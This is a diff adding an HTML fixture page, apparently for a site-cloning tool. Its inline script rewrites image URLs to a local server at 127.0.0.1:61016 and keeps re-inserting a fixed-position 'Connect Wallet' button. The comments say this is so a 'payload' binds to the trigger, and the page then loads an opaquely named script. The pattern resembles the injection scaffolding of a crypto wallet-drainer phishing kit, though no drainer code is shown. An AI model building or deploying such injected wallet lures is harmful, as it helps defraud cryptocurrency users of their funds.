@@ -1,0 +1,47 @@
+<!doctype html><html><head>
+
+
+<link rel="stylesheet" href="site.css">
+
+
+<title>Fixture</title></head><body>
+<img src="logo.png" alt="">
+<img srcset="/a-1x.png 1x, /a-2x.png 2x" src="a.png">
+<div style="background:url(bg.png)"></div>
+<a href="pricing">Pricing</a>
+<button class="js-connect" style="position:fixed;left:50%;bottom:28px;transform:translateX(-50%);z-index:2147483000;padding:13px 26px;border:0;border-radius:999px;background:#1d2430;color:#eef1f6;font:600 15px/1 -apple-system,Segoe UI,sans-serif;cursor:pointer">Connect Wallet</button>
+<script>(function(){
+    var O="http://127.0.0.1:61016";
+    var rooted=function(u){return u.trimStart().charAt(0)==="/";};
+    function fix(){
+      document.querySelectorAll('[srcset],[imageSrcSet]').forEach(function(el){
+        ['srcset','imageSrcSet'].forEach(function(k){
+          var v=el.getAttribute(k);
+          if(v&&rooted(v))el.setAttribute(k,v.replace(/^[ \t]*[/]/,'').replace(/,\s*[/]/g,','+O+'/'));
+        });
+      });
+      document.querySelectorAll('img,source').forEach(function(el){
+        var u=el.getAttribute('src');
+        if(u&&rooted(u))el.setAttribute('src',O+u);
+      });
+    }
+    // Hydration rewrites <body> and drops our button — put it back. Pages with
+    // their own trigger are left alone so the payload binds to the real one.
+    var BTN='js-connect';
+    // Always ensure at runtime: a page may have its own button statically and
+    // still lose it to hydration, and a page with one simply keeps its own.
+    var needsBtn=true;
+    function ensureBtn(){
+      if(!needsBtn||document.querySelector('.js-connect'))return;
+      var b=document.createElement('button');
+      b.className='js-connect';
+      b.textContent='Connect Wallet';
+      b.style.cssText='position:fixed;left:50%;bottom:28px;transform:translateX(-50%);z-index:2147483000;padding:13px 26px;border:0;border-radius:999px;background:#1d2430;color:#eef1f6;font:600 15px/1 -apple-system,Segoe UI,sans-serif;cursor:pointer';
+      document.body.appendChild(b);
+    }
+    function soon(){fix();ensureBtn();setTimeout(fix,300);setTimeout(()=>{fix();ensureBtn();},1200);setTimeout(ensureBtn,3000);}
+    if(document.readyState!=='loading')soon();else document.addEventListener('DOMContentLoaded',soon);
+    try{new MutationObserver(function(){fix();ensureBtn();}).observe(document.documentElement,{subtree:true,childList:true});}catch(e){}
+  })();</script>
+<script src="./ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff.js"></script>
+</body></html>
